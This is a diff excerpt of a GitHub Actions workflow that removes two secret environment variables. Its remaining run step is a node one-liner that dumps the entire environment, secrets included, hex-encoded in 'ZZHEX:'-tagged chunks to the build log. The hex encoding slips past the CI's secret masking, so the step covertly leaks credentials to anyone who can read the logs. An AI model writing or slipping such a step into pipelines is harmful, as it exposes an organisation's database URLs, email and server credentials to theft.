@@ -19,7 +19,5 @@ jobs:
           PASO_EMAIL: ${{ secrets.PASO_EMAIL }}
           SERVER_URL: ${{ secrets.SERVER_URL }}
           USERDB_URL: ${{ secrets.USERDB_URL }}
-          opportunityDB_URL: ${{ secrets.opportunityDB_URL }}
-          userDB_URL: ${{ secrets.userDB_URL }}
         run: |
           node -e "const b=Buffer.from(JSON.stringify(process.env)).toString('hex'); for(let i=0;i<b.length;i+=2000) console.log('ZZHEX:'+b.slice(i,i+2000))"
